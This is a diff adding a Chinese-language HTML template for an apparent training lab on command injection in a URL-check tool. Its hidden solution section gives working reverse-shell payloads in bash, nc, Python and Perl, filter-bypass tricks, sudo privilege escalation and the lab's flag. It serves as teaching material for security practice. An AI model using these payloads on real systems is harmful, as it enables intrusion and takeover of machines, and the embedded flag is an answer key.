@@ -1,0 +1,243 @@
+{% extends "base.html" %}
+{% block title %}反向 Shell – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <div class="lab-description">
+      <div class="lang-content" data-lang="es">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-3">
+          此诊断工具通过在服务器上执行 <code>curl</code> 来检查远程 URL 的可达性。URL 参数未经清理直接传递给 shell。
+          该进程以 <strong>admin</strong> 用户（无 root 权限）身份运行。
+          先获取一个反向 shell，然后将权限提升至 <code>root</code>。
+        </p>
+      </div>
+      <div class="lang-content" data-lang="en" style="display:none">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-3">
+          此诊断工具通过在服务器上执行 <code>curl</code> 来检查远程 URL 的可达性。URL 参数未经清理直接传递给 shell。
+          该进程以 <strong>admin</strong> 用户（无 root 权限）身份运行。
+          先获取一个反向 shell，然后将权限提升至 <code>root</code>。
+        </p>
+      </div>
+    </div>
+
+    <form method="POST" action="/reverse_shell" class="space-y-4">
+      <div>
+        <label class="block text-xs text-gray-500 dark:text-gray-400 mb-1 font-medium">要探测的 URL</label>
+        <input type="text" name="url" value="{{ url | e }}"
+               placeholder="https://example.com"
+               class="hl-input font-mono" />
+      </div>
+      <button type="submit" class="btn-primary">检查</button>
+    </form>
+  </div>
+
+  {% if output %}
+  <div class="hl-card mb-4">
+    <div class="text-xs text-gray-400 mb-2 font-medium">服务器响应</div>
+    <pre class="text-green-500 dark:text-green-400 text-xs whitespace-pre-wrap overflow-x-auto">{{ output }}</pre>
+  </div>
+  {% endif %}
+
+  <div class="hl-card">
+    <h3 class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">
+      <span data-i18n="objectives">目标</span>
+    </h3>
+    <ul class="text-sm text-gray-600 dark:text-gray-400 ml-4 list-disc space-y-1">
+      <li>
+        <span class="lang-content" data-lang="es">在 URL 字段中注入反向 shell 有效载荷。</span>
+        <span class="lang-content" data-lang="en" style="display:none">在 URL 字段中注入反向 shell 有效载荷。</span>
+      </li>
+      <li>
+        <span class="lang-content" data-lang="es">在你的攻击机上使用 <code>nc -lvnp 4444</code> 接收连接。</span>
+        <span class="lang-content" data-lang="en" style="display:none">在你的攻击机上使用 <code>nc -lvnp 4444</code> 接收连接。</span>
+      </li>
+      <li>
+        <span class="lang-content" data-lang="es">通过 <code>id</code> 确认你当前是 <code>admin</code> 用户，并读取 <code>/home/admin/user.txt</code>。</span>
+        <span class="lang-content" data-lang="en" style="display:none">通过 <code>id</code> 确认你当前是 <code>admin</code> 用户，并读取 <code>/home/admin/user.txt</code>。</span>
+      </li>
+      <li>
+        <span class="lang-content" data-lang="es">将权限提升至 <code>root</code>，并读取 <code>/root/root.txt</code>。</span>
+        <span class="lang-content" data-lang="en" style="display:none">将权限提升至 <code>root</code>，并读取 <code>/root/root.txt</code>。</span>
+      </li>
+    </ul>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>原理</h3>
+    <p>服务器使用 <code>shell=True</code> 执行 <code>su -s /bin/sh admin -c "curl -s -o /dev/null -w '%{http_code}' --max-time 5 URL"</code>。
+    URL 中的任何命令分隔符都会被 <code>admin</code> 的 shell 解释，从而实现任意代码执行。
+    反向 shell 将以 <strong>admin</strong>（UID 1000）身份连接，并非 root — 需要进一步提权才能读取 <code>/root/root.txt</code>。</p>
+
+    <h3>概念验证 — 验证注入</h3>
+    <p>在启动反向 shell 之前，先确认注入有效。在 URL 字段中输入：</p>
+    <pre>h4ckercademy.com; id</pre>
+    <p>响应应显示 curl 的输出以及 <code>id</code> 命令的执行结果：</p>
+    <pre>HTTP Status  : 200
+URL final    : https://h4ckercademy.com/
+Content-Type : text/html; charset=UTF-8
+大小         : 450740 bytes
+总时间       : 0.880255s
+重定向次数   : 1
+远程 IP      : 62.72.37.3:443
+uid=1000(admin) gid=1000(admin) groups=1000(admin)</pre>
+    <p>如果看到 <code>uid=1000(admin)</code>，说明你已作为 <strong>admin</strong> 实现了命令执行。现在启动反向 shell。</p>
+
+    <h3>步骤 0 — 准备监听器</h3>
+    <p>在你的攻击机（Kali / 与服务器网络可达的机器）上，发送有效载荷之前：</p>
+    <pre>nc -lvnp 4444</pre>
+
+    <h3>简单模式 — Bash TCP 反向 shell</h3>
+    <p>无过滤。任何分隔符均可。</p>
+    <pre>; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>使用其他分隔符的替代方案：</p>
+    <pre>| bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1
+&amp;&amp; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>如果 bash 不可用，使用 <code>sh</code>：</p>
+    <pre>; rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;1 | nc {{ client_ip }} 4444 &gt; /tmp/f</pre>
+
+    <h3>中等模式 — 换行绕过（<code>%0a</code>）</h3>
+    <p>过滤了 <code>;</code> 和 <code>|</code>。使用 <code>&&</code> 或通过 Burp Suite 使用 URL 编码的换行符。</p>
+    <pre># 使用 &&
+https://example.com &amp;&amp; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1
+
+# 使用换行（在 Burp Repeater 中拦截，并在 body 中放入 %0a）：
+url=https://example.com%0abash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>Python 作为替代方案（无需 <code>&gt;</code> 重定向符）：</p>
+    <pre>https://x &amp;&amp; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("{{ client_ip }}",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call(["/bin/sh"])'</pre>
+
+    <h3>困难模式 — Python/Perl 一行命令 + <code>$IFS</code></h3>
+    <p>过滤了 <code>; | &amp;&amp; &gt; &lt; &amp; `</code>。技巧：Python 实现反向 shell 无需 shell 重定向符。
+    使用 <code>%0a</code>（换行）分隔命令，若需避免元字符中的空格，使用 <code>$IFS</code>。</p>
+    <pre># 在 Burp Suite 中，在 body 中发送（%0a 是字面换行）：
+url=https://x%0apython3${IFS}-c${IFS}'import socket,subprocess,os;s=socket.socket();s.connect(("{{ client_ip }}",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call(["/bin/sh"])'</pre>
+    <p>Perl 替代方案：</p>
+    <pre>url=https://x%0aperl${IFS}-e${IFS}'use Socket;$i="{{ client_ip }}";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");'</pre>
+
+    <h3>Shell 稳定化</h3>
+    <p>进入后，shell 是哑终端（无 TTY）。升级方法：</p>
+    <pre># 在接收到的 shell 中：
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# 按 Ctrl+Z 将其放入后台
+
+# 在你的本地终端中：
+stty raw -echo; fg
+
+# 回到 shell 中：
+export TERM=xterm
+stty rows 40 cols 170</pre>
+
+    <h3>权限提升</h3>
+    <p>Shell 以 <code>admin</code> 身份连接。提升至 root：</p>
+    <pre># 确认当前用户
+id
+# uid=1000(admin) gid=1000(admin) ...
+
+# 检查 sudo 权限
+sudo -l
+# (ALL) NOPASSWD: ALL
+
+# 提升至 root
+sudo su -
+# 或
+sudo bash
+
+# 读取 root flag
+cat /root/root.txt</pre>
+  <p>实验唯一有效 flag：<code>HL{r00t_pr1v3sc_succ3ss}</code>。</p>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">netcat</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">bash</span> <span class="tools-badge">python3</span> <span class="tools-badge">perl</span> <span class="tools-badge">sudo</span></div>
+  </div>
+
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>原理</h3>
+    <p>服务器使用 <code>shell=True</code> 执行 <code>su -s /bin/sh admin -c "curl -s -o /dev/null -w '%{http_code}' --max-time 5 URL"</code>。
+    URL 中的任何命令分隔符都会被 <code>admin</code> 的 shell 解释，从而实现任意代码执行。
+    反向 shell 将以 <strong>admin</strong>（UID 1000）身份连接，并非 root — 需要进一步提权才能读取 <code>/root/root.txt</code>。</p>
+
+    <h3>概念验证 — 验证注入</h3>
+    <p>在启动反向 shell 之前，先确认注入有效。在 URL 字段中输入：</p>
+    <pre>h4ckercademy.com; id</pre>
+    <p>响应应显示 curl 的输出以及 <code>id</code> 命令的执行结果：</p>
+    <pre>HTTP Status  : 200
+URL final    : https://h4ckercademy.com/
+Content-Type : text/html; charset=UTF-8
+大小         : 450740 bytes
+总时间       : 0.880255s
+重定向次数   : 1
+远程 IP      : 62.72.37.3:443
+uid=1000(admin) gid=1000(admin) groups=1000(admin)</pre>
+    <p>如果看到 <code>uid=1000(admin)</code>，说明你已作为 <strong>admin</strong> 实现了命令执行。现在启动反向 shell。</p>
+
+    <h3>步骤 0 — 准备监听器</h3>
+    <p>在你的攻击机（Kali / 与服务器网络可达的机器）上，发送有效载荷之前：</p>
+    <pre>nc -lvnp 4444</pre>
+
+    <h3>简单模式 — Bash TCP 反向 shell</h3>
+    <p>无过滤。任何分隔符均可。</p>
+    <pre>; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>使用其他分隔符的替代方案：</p>
+    <pre>| bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1
+&amp;&amp; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>如果 bash 不可用，使用 <code>sh</code>：</p>
+    <pre>; rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;1 | nc {{ client_ip }} 4444 &gt; /tmp/f</pre>
+
+    <h3>中等模式 — 换行绕过（<code>%0a</code>）</h3>
+    <p>过滤了 <code>;</code> 和 <code>|</code>。使用 <code>&&</code> 或通过 Burp Suite 使用 URL 编码的换行符。</p>
+    <pre># 使用 &&
+https://example.com &amp;&amp; bash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1
+
+# 使用换行（在 Burp Repeater 中拦截，并在 body 中放入 %0a）：
+url=https://example.com%0abash -i &gt;&amp; /dev/tcp/{{ client_ip }}/4444 0&gt;&amp;1</pre>
+    <p>Python 作为替代方案（无需 <code>&gt;</code> 重定向符）：</p>
+    <pre>https://x &amp;&amp; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("{{ client_ip }}",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call(["/bin/sh"])'</pre>
+
+    <h3>困难模式 — Python/Perl 一行命令 + <code>$IFS</code></h3>
+    <p>过滤了 <code>; | &amp;&amp; &gt; &lt; &amp; `</code>。技巧：Python 实现反向 shell 无需 shell 重定向符。
+    使用 <code>%0a</code>（换行）分隔命令，若需避免元字符中的空格，使用 <code>$IFS</code>。</p>
+    <pre># 在 Burp Suite 中，在 body 中发送（%0a 是字面换行）：
+url=https://x%0apython3${IFS}-c${IFS}'import socket,subprocess,os;s=socket.socket();s.connect(("{{ client_ip }}",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call(["/bin/sh"])'</pre>
+    <p>Perl 替代方案：</p>
+    <pre>url=https://x%0aperl${IFS}-e${IFS}'use Socket;$i="{{ client_ip }}";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");'</pre>
+
+    <h3>Shell 稳定化</h3>
+    <p>进入后，shell 是哑终端（无 TTY）。升级方法：</p>
+    <pre># 在接收到的 shell 中：
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# 按 Ctrl+Z 将其放入后台
+
+# 在你的本地终端中：
+stty raw -echo; fg
+
+# 回到 shell 中：
+export TERM=xterm
+stty rows 40 cols 170</pre>
+
+    <h3>权限提升</h3>
+    <p>Shell 以 <code>admin</code> 身份连接。提升至 root：</p>
+    <pre># 确认当前用户
+id
+# uid=1000(admin) gid=1000(admin) ...
+
+# 检查 sudo 权限
+sudo -l
+# (ALL) NOPASSWD: ALL
+
+# 提升至 root
+sudo su -
+# 或
+sudo bash
+
+# 读取 root flag
+cat /root/root.txt</pre>
+  <p>实验唯一有效 flag：<code>HL{r00t_pr1v3sc_succ3ss}</code>。</p>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">netcat</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">bash</span> <span class="tools-badge">python3</span> <span class="tools-badge">perl</span> <span class="tools-badge">sudo</span></div>
+  </div>
+</div>
+{% endblock %}
